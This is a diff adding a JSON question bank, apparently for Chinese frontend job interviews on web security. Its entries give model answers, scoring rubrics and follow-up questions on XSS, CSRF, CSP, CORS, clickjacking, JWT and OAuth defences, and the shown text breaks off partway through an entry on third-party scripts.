@@ -1,0 +1,2521 @@
+{
+  "domain": "31",
+  "domainName": "安全架构",
+  "total": 73,
+  "questions": [
+    {
+      "id": "FB-31-CO-B-001",
+      "title": "XSS 有哪几种类型？前端分别如何防御？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "XSS",
+        "安全防御",
+        "输入输出编码",
+        "CSP"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请说明 XSS 的主要类型、攻击原理，以及前端在日常开发中可采取的防御措施。",
+      "answer": "XSS（跨站脚本攻击）是攻击者向页面注入可执行脚本，使其在受害者浏览器中运行。\n\n主要类型：\n- **反射型 XSS**：恶意脚本通过 URL 参数传入，服务端直接回显到页面，需要诱导用户点击链接。\n- **存储型 XSS**：恶意内容被持久化到数据库/后端存储，所有浏览该内容的用户都会触发。\n- **DOM 型 XSS**：不经过服务端，前端通过 `innerHTML`、`eval`、`location.href` 等操作把不可信数据写入 DOM 或执行。\n\n前端防御：\n1. **输出编码**：把用户输入展示到页面时，使用框架自带插值（如 Vue `&#123;&#123; &#125;&#125;`、React 文本节点）自动转义 HTML。\n2. **避免危险 API**：慎用 `innerHTML`、`document.write`、`eval`；如必须使用，先经过 DOMPurify 等库净化。\n3. **CSP**：配置内容安全策略，限制脚本来源，禁止内联脚本或启用 nonce/hash。\n4. **Cookie 安全**：设置 `HttpOnly`、`Secure`、`SameSite`，降低脚本窃取 Cookie 的影响。\n5. **输入校验**：在表单/搜索框限制字符类型和长度，但仅作为辅助，不能替代输出编码。",
+      "scoring": "- 类型区分（40%）：能否清晰区分反射、存储、DOM 三种 XSS\n- 防御措施（40%）：输出编码、CSP、危险 API、Cookie 安全\n- 风险意识（20%）：是否理解输入校验不能替代输出编码",
+      "mistakes": "- 认为只要过滤 `<script>` 就能防 XSS，忽略了事件处理器、伪协议等绕过方式。\n- 混淆 DOM XSS 与反射 XSS，认为 DOM XSS 也需要服务端参与。",
+      "followUps": "- 如果项目使用富文本编辑器，如何平衡功能与 XSS 防御？\n- CSP 设置为 `default-src 'self'` 可能带来哪些业务影响？",
+      "related": "- [FB-31-CO-A-005 CSP nonce 与 hash 的区别是什么](#FB-31-CO-A-005)\n- [FB-31-CO-P-003 如何设计前端安全 SDK 防御 XSS](#FB-31-CO-P-003)",
+      "resources": "- [OWASP XSS Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html)\n- [MDN CSP](https://developer.mozilla.org/zh-CN/docs/Web/HTTP/CSP)",
+      "oralAnswer": "> XSS 分为反射型、存储型和 DOM 型。反射型通过 URL 参数触发，存储型把恶意脚本存到服务端，DOM 型则完全在前端由不可信数据触发。防御上，最重要的是输出编码，使用框架插值自动转义；少用 innerHTML 和 eval；配置 CSP 限制脚本来源；Cookie 加 HttpOnly 和 SameSite；输入校验只能做辅助。\n\n---\n\n<a id=\"FB-31-CO-B-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-001"
+    },
+    {
+      "id": "FB-31-CO-B-002",
+      "title": "CSRF 的攻击原理是什么？前端如何配合防御？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSRF",
+        "SameSite",
+        "Token",
+        "Cookie 安全"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "解释 CSRF 的攻击流程，并说明前端与后端协作时常用的防御方案。",
+      "answer": "CSRF（跨站请求伪造）利用用户已登录的会话，诱导浏览器自动携带 Cookie 向目标站点发起非预期请求。\n\n攻击流程：\n1. 用户登录银行站点 A，Cookie 中保存了会话凭证。\n2. 用户在未退出 A 的情况下访问恶意站点 B。\n3. B 中的表单/图片自动向 A 发起转账请求，浏览器自动带上 A 的 Cookie。\n4. A 验证 Cookie 通过，执行操作。\n\n防御方案：\n- **SameSite Cookie**：将 Cookie 设为 `SameSite=Lax` 或 `Strict`，阻止跨站请求自动携带。\n- **CSRF Token**：后端生成一次性 Token，前端在表单或请求头中携带，攻击者无法获取。\n- **双重 Cookie**：把 Token 同时写入 Cookie 和请求头，后端比对。\n- **验证 Origin/Referer**：后端检查请求来源。\n- **用户交互确认**：敏感操作要求二次确认或验证码。\n\n前端配合：\n- 确保 AJAX 库（如 axios）在请求头中携带 CSRF Token。\n- 不绕过浏览器的同源策略或 Cookie 安全属性。",
+      "scoring": "- 攻击流程（40%）：能否说明自动携带 Cookie 和诱导访问的关键\n- 防御方案（40%）：SameSite、Token、Referer/Origin\n- 前后端分工（20%）：前端主要配合 Token 与 Cookie 策略",
+      "mistakes": "- 认为 CSRF 是 XSS 的一种，或把防御 XSS 的方案用于 CSRF。\n- 前端只依赖 `SameSite` 而忽略 Token，导致旧浏览器或跨站子请求场景失守。",
+      "followUps": "- `SameSite=None; Secure` 的使用场景是什么？\n- 如果前端使用 JWT 存储在 localStorage，是否还存在 CSRF 风险？",
+      "related": "- [FB-31-CO-B-001 XSS 有哪几种类型](#FB-31-CO-B-001)\n- [FB-31-CO-A-002 JWT 安全使用与风险](#FB-31-CO-A-002)",
+      "resources": "- [OWASP CSRF Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html)",
+      "oralAnswer": "> CSRF 是攻击者诱导已登录用户访问恶意页面，让浏览器自动携带目标站点的 Cookie 发起请求。防御上后端主要靠 SameSite Cookie、CSRF Token、Referer/Origin 校验；前端则要正确携带 Token，并配合 Cookie 安全属性。SameSite=Lax 能挡住大部分跨站 POST。\n\n---\n\n<a id=\"FB-31-CO-B-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-002"
+    },
+    {
+      "id": "FB-31-CO-B-003",
+      "title": "CSP 的作用是什么？如何在前端项目中落地？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "内容安全策略",
+        "XSS",
+        "安全响应头"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请介绍 CSP 的核心能力，并说明在项目中引入 CSP 时的配置思路与注意事项。",
+      "answer": "CSP（Content Security Policy）通过 HTTP 响应头告诉浏览器哪些来源的资源可以执行/加载，从而限制 XSS、数据注入等攻击。\n\n核心指令：\n- `default-src`：默认资源来源。\n- `script-src`：脚本来源，可配合 `'nonce-xxx'` 或 `'sha256-xxx'` 允许内联脚本。\n- `style-src`：样式来源。\n- `img-src`、`font-src`、`connect-src`：分别控制图片、字体、网络请求。\n- `frame-ancestors`：控制哪些页面可以嵌入当前页。\n- `report-uri` / `report-to`：上报违规日志。\n\n落地步骤：\n1. 先以 `Content-Security-Policy-Report-Only` 收集违规报告。\n2. 根据报告调整白名单，处理内联脚本和动态插入的资源。\n3. 正式启用 `Content-Security-Policy`，建议从 `default-src 'self'` 开始逐步放宽。\n4. 与 CI 结合，禁止新增内联脚本或外部域名未加入白名单。\n\n注意事项：\n- `'unsafe-inline'` 会显著削弱防护效果，应尽量避免。\n- 第三方 SDK、埋点、客服脚本需要单独加白名单。\n- 上报端要做防刷和限流。",
+      "scoring": "- 核心指令理解（40%）：能列举关键指令并说明用途\n- 落地步骤（40%）：Report-Only、收集、启用、CI 集成\n- 注意事项（20%）：unsafe-inline、第三方脚本、上报治理",
+      "mistakes": "- 直接启用严格策略导致业务大面积报错，未先 Report-Only。\n- 使用 `'unsafe-inline'` 而不使用 nonce/hash，使 CSP 形同虚设。",
+      "followUps": "- 如果业务必须内联脚本，有哪些 CSP 兼容方案？\n- 如何防止 CSP 上报接口被恶意刷量？",
+      "related": "- [FB-31-CO-A-005 CSP nonce 与 hash 的区别是什么](#FB-31-CO-A-005)\n- [FB-31-SE-P-002 CSP 绕过与深度防御](#FB-31-SE-P-002)",
+      "resources": "- [MDN CSP](https://developer.mozilla.org/zh-CN/docs/Web/HTTP/CSP)",
+      "oralAnswer": "> CSP 是内容安全策略，通过响应头限制浏览器只能加载指定来源的资源，从而防御 XSS。核心指令有 script-src、default-src、frame-ancestors 等。落地时先开 Report-Only 收集违规，再逐步收紧；避免 unsafe-inline，可以用 nonce 或 hash 兼容内联脚本；第三方 SDK 要单独加白名单。\n\n---\n\n<a id=\"FB-31-CO-B-004\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-003"
+    },
+    {
+      "id": "FB-31-CO-B-004",
+      "title": "HTTPS/TLS 在前端安全中起到什么作用？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "HTTPS",
+        "TLS",
+        "中间人攻击",
+        "证书"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "请简述 HTTPS/TLS 的工作原理，以及它如何保护前端应用和用户数据。",
+      "answer": "HTTPS = HTTP + TLS/SSL，通过加密和身份认证防止数据在传输过程中被窃听、篡改或伪造。\n\n核心作用：\n- **加密**：TLS 握手后生成会话密钥，后续通信使用对称加密，防止中间人窃听。\n- **完整性**：MAC（消息认证码）确保数据未被篡改。\n- **身份认证**：服务端证书由受信 CA 签发，客户端验证域名与证书链，防止钓鱼站点。\n\nTLS 握手简化流程：\n1. 客户端发送支持的加密套件和随机数。\n2. 服务端返回证书、选定的加密套件和随机数。\n3. 客户端验证证书，生成 Pre-Master Secret 并用公钥加密发送。\n4. 双方通过随机数和 Pre-Master Secret 派生会话密钥。\n\n前端注意：\n- 全站强制 HTTPS，HSTS 头防止降级攻击。\n- 资源（图片、脚本、API）避免混合内容（mixed content）。\n- 使用 HTTP/2 或 HTTP/3 提升性能与安全。",
+      "scoring": "- 原理说明（40%）：加密、完整性、身份认证\n- 握手流程（30%）：随机数、证书验证、会话密钥派生\n- 前端实践（30%）：HSTS、混合内容、全站 HTTPS",
+      "mistakes": "- 认为 HTTPS 只是加密，忽略了防篡改和身份认证。\n- 站点 HTTPS 但引用了 HTTP 资源，造成混合内容警告或被拦截。",
+      "followUps": "- TLS 1.2 与 TLS 1.3 的主要区别是什么？\n- 如果证书过期，前端应该如何优雅降级？",
+      "related": "- [FB-31-CO-A-006 前端敏感数据存储有哪些风险](#FB-31-CO-A-006)",
+      "resources": "- [MDN HTTPS](https://developer.mozilla.org/zh-CN/docs/Glossary/https)",
+      "oralAnswer": "> HTTPS 通过 TLS 提供加密、完整性和身份认证。它防止中间人窃听和篡改，并通过证书验证服务端身份。前端要全站 HTTPS，加 HSTS，避免混合内容。\n\n---\n\n<a id=\"FB-31-CO-B-005\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-004"
+    },
+    {
+      "id": "FB-31-CO-B-005",
+      "title": "前端敏感数据存储有哪些风险？localStorage、sessionStorage、Cookie 该如何选择？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "敏感数据",
+        "localStorage",
+        "sessionStorage",
+        "Cookie",
+        "存储安全"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "比较 localStorage、sessionStorage、Cookie 在安全上的差异，并说明敏感数据在前端存储的原则。",
+      "answer": "| 存储 | 容量 | 生命周期 | 随请求发送 | 安全性 |\n|------|------|----------|------------|--------|\n| Cookie | ~4KB | 可设置过期 | 是 | 可设 HttpOnly/Secure/SameSite |\n| localStorage | ~5MB | 持久 | 否 | 同源 XSS 可读取 |\n| sessionStorage | ~5MB | 标签页关闭 | 否 | 同源 XSS 可读取 |\n\n风险：\n- XSS 脚本可读取 localStorage/sessionStorage 中的 Token、个人数据。\n- Cookie 若未设 `HttpOnly`，脚本也能窃取。\n- 敏感数据持久化到本地，可能被恶意插件、同步备份或共享设备泄露。\n\n选择原则：\n- **尽量不在前端存敏感数据**：如用户身份证号、密码明文等。\n- **Token**：优先使用 `HttpOnly` Cookie + SameSite，避免前端 JS 接触。\n- **临时状态**：使用 sessionStorage 或内存，页面关闭即失效。\n- **非敏感配置**：localStorage 可缓存，但需校验完整性（签名）。\n- **加密不是万能**：前端加密密钥也会暴露给攻击者，只能增加读取门槛。",
+      "scoring": "- 存储对比（40%）：容量、生命周期、是否随请求发送\n- 风险识别（30%）：XSS、持久化、备份泄露\n- 选择原则（30%）：敏感数据最小化、HttpOnly Cookie、内存优先",
+      "mistakes": "- 把 JWT 放在 localStorage 认为比 Cookie 安全，实际上 XSS 可一键窃取。\n- 对前端加密过度信任，忽略密钥管理问题。",
+      "followUps": "- 如果业务要求 Token 在多个子域共享，如何安全实现？\n- 移动端 WebView 的 Cookie 与浏览器 Cookie 有何差异？",
+      "related": "- [FB-31-CO-A-002 JWT 安全使用与风险](#FB-31-CO-A-002)\n- [FB-31-CO-A-006 会话管理应该注意哪些安全点](#FB-31-CO-A-006)",
+      "resources": "- [OWASP HTML5 Security Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html)",
+      "oralAnswer": "> localStorage 和 sessionStorage 容量大但可被 XSS 读取；Cookie 会随请求发送，可设 HttpOnly、Secure、SameSite。敏感数据尽量不放前端，Token 优先用 HttpOnly Cookie，临时状态放内存或 sessionStorage。\n\n---\n\n<a id=\"FB-31-CO-B-006\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-005"
+    },
+    {
+      "id": "FB-31-CO-B-006",
+      "title": "CORS 预检请求的作用是什么？前端如何正确配置？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CORS",
+        "预检请求",
+        "同源策略",
+        "跨域"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "请说明 CORS 预检请求（Preflight）的触发条件和作用，并说明前端在开发/生产环境中应如何配合。",
+      "answer": "CORS（跨域资源共享）是浏览器在非同源请求时实施的安全机制。预检请求用于询问服务器是否允许某些“非简单”跨域请求。\n\n触发预检的条件：\n- 方法不是 GET/HEAD/POST，或 Content-Type 不是 `application/x-www-form-urlencoded`、`multipart/form-data`、`text/plain`。\n- 请求头包含自定义头（如 `Authorization`、`X-Requested-With`）。\n\n预检流程：\n1. 浏览器自动发送 `OPTIONS` 请求到目标地址，携带 `Origin`、`Access-Control-Request-Method`、`Access-Control-Request-Headers`。\n2. 服务端返回 `Access-Control-Allow-Origin`、允许的方法、头、缓存时间 `Access-Control-Max-Age`。\n3. 通过后才发送真实请求。\n\n前端配合：\n- 不要在代码里手动发 OPTIONS，交给浏览器自动处理。\n- 自定义头需在后端白名单中声明。\n- 生产环境避免 `Access-Control-Allow-Origin: *` 配合凭据，应指定精确域名。\n- 缓存预检结果，减少重复 OPTIONS。",
+      "scoring": "- 预检触发条件（40%）：方法、Content-Type、自定义头\n- 预检作用（30%）：安全协商、浏览器自动机制\n- 前端配置（30%）：自定义头、凭据、缓存",
+      "mistakes": "- 把 CORS 当作前端错误，试图在前端“关闭”跨域。\n- 生产环境使用 `*` 且允许 `withCredentials`，导致凭据泄露风险。",
+      "followUps": "- 简单请求为什么不需要预检？\n- 如果后端只返回了 `Access-Control-Allow-Origin: *`，前端携带 Cookie 会怎样？",
+      "related": "- [FB-31-CO-A-003 第三方脚本风险与沙箱](#FB-31-CO-A-003)",
+      "resources": "- [MDN CORS](https://developer.mozilla.org/zh-CN/docs/Web/HTTP/CORS)",
+      "oralAnswer": "> CORS 预检是浏览器对非简单跨域请求先发一个 OPTIONS 询问服务器是否允许。触发条件包括非 GET/HEAD/POST 方法、自定义请求头等。前端不需要手动发 OPTIONS，只要保证自定义头在后端白名单，生产环境不要把 Origin 设为 * 同时还允许携带 Cookie。\n\n---\n\n<a id=\"FB-31-CO-B-007\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-006"
+    },
+    {
+      "id": "FB-31-CO-B-007",
+      "title": "什么是点击劫持？前端有哪些防御手段？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "点击劫持",
+        "X-Frame-Options",
+        "frame-ancestors",
+        "UI 安全"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "解释点击劫持的攻击方式，并列举前端/服务端可配置的防御响应头。",
+      "answer": "点击劫持（Clickjacking）是攻击者把目标网站通过 iframe 嵌入到恶意页面，并覆盖透明层，诱导用户点击目标站点的按钮。\n\n防御手段：\n- **X-Frame-Options**：`DENY`（禁止任何框架嵌入）、`SAMEORIGIN`（仅同域可嵌入）、`ALLOW-FROM uri`（已废弃）。\n- **CSP frame-ancestors**：更现代的方案，如 `frame-ancestors 'self' https://partner.com;`。\n- **JavaScript 破帧**：页面顶部脚本检查 `window.top === window.self`，若不是则跳转。但可被禁用 JS 绕过，仅作补充。\n- **敏感操作二次确认**：转账、删除等关键操作需要二次弹窗或验证码，降低被诱导点击的影响。\n\n配置建议：\n- 全站默认 `X-Frame-Options: DENY` 或 `SAMEORIGIN`。\n- 需要被第三方嵌入的页面用 CSP `frame-ancestors` 精确授权。",
+      "scoring": "- 攻击原理（40%）：iframe 嵌入、透明层诱导\n- 防御头（40%）：X-Frame-Options、frame-ancestors\n- 补充措施（20%）：破帧脚本、二次确认",
+      "mistakes": "- 只配置前端 JS 破帧，忽略响应头，导致无 JS 环境被绕过。\n- 把 `X-Frame-Options` 与 CSP 混用规则，导致冲突。",
+      "followUps": "- 如果业务需要把页面嵌入到多个合作方域名，如何优雅管理白名单？\n- 微信公众号 H5 被嵌入 WebView，是否需要防御点击劫持？",
+      "related": "- [FB-31-CO-B-003 CSP 的作用是什么](#FB-31-CO-B-003)",
+      "resources": "- [OWASP Clickjacking Defense Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Clickjacking_Defense_Cheat_Sheet.html)",
+      "oralAnswer": "> 点击劫持是把目标页面嵌到 iframe 里，上面盖透明层诱导用户点击。防御主要靠 X-Frame-Options 和 CSP 的 frame-ancestors，指定谁能嵌入；也可以用 JS 破帧和敏感操作二次确认做补充。\n\n---\n\n<a id=\"FB-31-CO-B-008\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-007"
+    },
+    {
+      "id": "FB-31-CO-B-008",
+      "title": "为什么输入校验不能替代输出编码？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "输入校验",
+        "输出编码",
+        "XSS",
+        "SQL 注入"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "请从安全架构角度解释输入校验与输出编码的关系，以及为什么不能只依赖输入校验。",
+      "answer": "输入校验和输出编码是不同层级的防御，互为补充。\n\n- **输入校验**：在数据进入系统时检查格式、类型、长度、白名单，目的是拒绝坏数据、保护业务逻辑。\n- **输出编码**：在数据被展示/执行时按目标上下文转义，目的是防止可信上下文被污染。\n\n为什么不能替代：\n1. **上下文多样**：同一段用户输入可能展示在 HTML、JavaScript、CSS、URL、SQL 等不同上下文，每种编码规则不同，输入阶段无法预知。\n2. **绕过手段多**：攻击者可能通过编码、大小写、注释绕过输入过滤。\n3. **数据持久化**：今天合法的数据，明天在新的展示方式下可能变成攻击载荷。\n4. **边界模糊**：系统内不同模块可能互相传递数据，输出编码是最后一道防线。\n\n最佳实践：\n- 输入做白名单校验和标准化。\n- 输出按上下文编码（HTML 实体、JS 字符串、URL 编码、CSS 转义）。\n- 使用框架默认转义，避免手写过滤规则。",
+      "scoring": "- 概念区分（40%）：输入校验 vs 输出编码\n- 不可替代原因（40%）：上下文、绕过、持久化\n- 最佳实践（20%）：白名单 + 上下文编码",
+      "mistakes": "- 在输入阶段过滤 `<script>` 后认为输出时无需转义。\n- 用正则替换做 HTML 过滤，导致绕过或误杀。",
+      "followUps": "- 在前后端分离架构中，输入校验应该放在哪一层？\n- 输出编码在不同上下文有哪些具体做法？",
+      "related": "- [FB-31-CO-B-001 XSS 有哪几种类型](#FB-31-CO-B-001)",
+      "resources": "- [OWASP XSS Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html)",
+      "oralAnswer": "> 输入校验是拒绝坏数据，输出编码是按目标上下文转义。不能替代是因为数据最终出现在 HTML、JS、CSS、URL 等不同上下文，输入时不知道；而且过滤规则容易被绕过。正确做法是两道防线都做：输入白名单校验，输出按上下文编码。\n\n---",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-008"
+    },
+    {
+      "id": "FB-31-CO-A-001",
+      "title": "OAuth 2.0 授权码流程中，前端扮演什么角色？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "OAuth 2.0",
+        "OIDC",
+        "授权码模式",
+        "Token",
+        "身份认证"
+      ],
+      "frequency": "high",
+      "duration": "5-7 分钟",
+      "description": "请描述 OAuth 2.0 授权码模式的完整流程，并说明前端在其中的安全职责。",
+      "answer": "OAuth 2.0 授权码模式是授权第三方应用访问用户资源的标准流程，前端通常是用户代理（User-Agent）。\n\n流程：\n1. 用户在前端点击“用 XX 登录”。\n2. 前端将用户重定向到授权服务器，携带 `client_id`、`redirect_uri`、`scope`、`state`。\n3. 用户登录并授权后，授权服务器重定向回 `redirect_uri`，携带**授权码**和 `state`。\n4. 前端把授权码交给后端。\n5. 后端用 `client_id` + `client_secret` + 授权码向授权服务器换取 Access Token/Refresh Token。\n6. 后端建立会话或把 Token 以安全方式返回给前端。\n\n前端安全职责：\n- **state 参数**：生成并校验随机 state，防止 CSRF 攻击。\n- **redirect_uri 一致性**：确保回调地址与注册地址一致，防止授权码被截获。\n- **不暴露 client_secret**：前端不应直接用授权码换 Token，否则 secret 泄露。\n- **PKCE**：在纯前端/移动端场景使用 PKCE（Proof Key for Code Exchange），防止授权码被拦截后滥用。\n- **安全存储 Token**：遵循最小权限原则，优先使用 HttpOnly Cookie 或短期内存存储。",
+      "scoring": "- 流程完整性（40%）：授权码、后端换 Token\n- 前端职责（40%）：state、redirect_uri、PKCE、secret 保护\n- 安全意识（20%）：Token 存储、最小权限",
+      "mistakes": "- 前端直接拿 client_secret 换 Token。\n- 忽略 state 校验，导致登录态被 CSRF 劫持。\n- 把 Access Token 长期存 localStorage。",
+      "followUps": "- OIDC 与 OAuth 2.0 的关系是什么？\n- 在 SPA 无后端的场景，Implicit 流程为什么不推荐？",
+      "related": "- [FB-31-CO-A-002 JWT 安全使用与风险](#FB-31-CO-A-002)\n- [FB-31-CO-B-005 前端敏感数据存储有哪些风险](#FB-31-CO-B-005)",
+      "resources": "- [OAuth 2.0 for Browser-Based Apps](https://datatracker.ietf.org/doc/html/draft-ietf-oauth-browser-based-apps)",
+      "oralAnswer": "> OAuth 2.0 授权码模式里，前端负责把用户重定向到授权服务器，拿到授权码后再交给后端换 Token。前端要确保 state 随机且校验，redirect_uri 一致，不泄露 client_secret；如果是纯前端应用，要用 PKCE。Token 优先用短期内存或 HttpOnly Cookie，不要长期放 localStorage。\n\n---\n\n<a id=\"FB-31-CO-A-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-001"
+    },
+    {
+      "id": "FB-31-CO-A-002",
+      "title": "JWT 在前端有哪些安全使用方式与常见风险？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "JWT",
+        "Token",
+        "签名",
+        "刷新令牌",
+        "安全存储"
+      ],
+      "frequency": "high",
+      "duration": "5-7 分钟",
+      "description": "说明 JWT 的组成部分，以及前端在存储、传输、刷新 JWT 时的安全注意事项。",
+      "answer": "JWT 由 Header.Payload.Signature 组成，Payload 只是 Base64Url 编码，**不是加密**，任何人可解码。\n\n安全使用方式：\n- **存储**：优先使用 `HttpOnly` Cookie + `SameSite`；避免 localStorage，防止 XSS 窃取。\n- **传输**：始终通过 HTTPS 发送；避免在 URL 中传递 JWT。\n- **有效期**：Access Token 设置较短有效期（分钟级），用 Refresh Token 续期。\n- **刷新机制**：Refresh Token 可轮转（rotation），每次刷新后下发新的 Refresh Token，旧的失效。\n- **签名算法**：服务端必须校验算法，禁止 `alg: none` 或弱算法。\n- **撤销**：敏感操作后使旧 Token 失效，必要时结合黑名单或短有效期。\n\n常见风险：\n- XSS 窃取 localStorage 中的 JWT。\n- 签名密钥泄露导致伪造。\n- Token 长期有效， stolen 后影响大。\n- 客户端解析 Payload 做权限判断，被篡改后前端逻辑被绕过（应以后端校验为准）。",
+      "scoring": "- JWT 结构（20%）：Header、Payload、Signature\n- 存储传输（30%）：HttpOnly Cookie、HTTPS、不在 URL 传递\n- 刷新与撤销（30%）：短有效期、Refresh Token 轮转\n- 风险意识（20%）：XSS、签名密钥、前端不依赖 Payload",
+      "mistakes": "- 认为 JWT 加密了 Payload。\n- 前端根据 JWT Payload 中的 role 做关键权限控制。\n- Refresh Token 也长期存 localStorage 且无轮转。",
+      "followUps": "- 如果业务必须让前端持有 JWT，如何降低风险？\n- JWT 与 Session Cookie 各适用于什么场景？",
+      "related": "- [FB-31-CO-B-005 前端敏感数据存储有哪些风险](#FB-31-CO-B-005)\n- [FB-31-CO-A-001 OAuth 2.0 授权码流程](#FB-31-CO-A-001)",
+      "resources": "- [OWASP JWT Security Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/JSON_Web_Token_for_Java_Cheat_Sheet.html)",
+      "oralAnswer": "> JWT 由 Header、Payload、Signature 组成，Payload 只是编码不是加密。前端尽量用 HttpOnly Cookie 存储，不要用 localStorage；通过 HTTPS 传输；Access Token 设短有效期，用 Refresh Token 轮转续期；服务端要校验签名算法，禁止 alg none。前端不要根据 Payload 自己做权限判断。\n\n---\n\n<a id=\"FB-31-CO-A-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-002"
+    },
+    {
+      "id": "FB-31-CO-A-003",
+      "title": "第三方脚本（埋点、客服、广告）有哪些安全风险？如何隔离？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "第三方脚本",
+        "供应链",
+        "沙箱",
+        "CSP",
+        "子资源完整性"
+      ],
+      "frequency": "medium",
+      "duration": "5-7 分钟",
+      "description": "请分析前端引入第三方脚本可能带来的安全与隐私风险，并说明常用的隔离与管控方案。",
+      "answer": "风险：\n- **数据窃取**：第三方脚本可读取页面 DOM、Cookie、localStorage、表单输入。\n- **供应链攻击**：第三方服务被入侵或恶意发布，导致前端加载恶意代码。\n- **页面篡改**：可修改按钮、钓鱼、注入广告或挖矿脚本。\n- **隐私合规**：未经同意采集用户数据，违反 GDPR/个人信息保护法。\n- **性能与可用性**：脚本故障或变慢影响主站。\n\n隔离与管控：\n- **CSP 白名单**：只允许特定域名的脚本执行。\n- **SRI（Subresource Integrity）**：为 CDN 脚本添加 `integrity` 属性，校验哈希。\n- **iframe 沙箱**：把第三方内容放到 sandbox iframe，限制其能力。\n- **代理与域名隔离**：通过自己域名加载第三方脚本，减少 Cookie 暴露。\n- **权限最小化**：使用 PostMessage 通信，不直接暴露全局对象。\n- **审计与版本锁定**：定期审计第三方依赖，锁定版本，监控网络请求。\n- **Consent 管理**：加载前获取用户同意，提供关闭选项。",
+      "scoring": "- 风险识别（40%）：数据窃取、供应链、篡改、合规\n- 隔离方案（40%）：CSP、SRI、iframe、代理\n- 治理措施（20%）：审计、版本锁定、Consent",
+      "mistakes": "- 无条件信任知名第三方服务商，忽略供应链风险。\n- 使用 `unsafe-inline` 或 `*` 方便加载第三方，削弱 CSP。",
+      "followUps": "- SRI 与 CSP 的 `require-sri-for` 如何配合使用？\n- 如果第三方脚本必须访问 DOM，如何最小化暴露面？",
+      "related": "- [FB-31-CO-A-004 前端供应链安全如何保障](#FB-31-CO-A-004)",
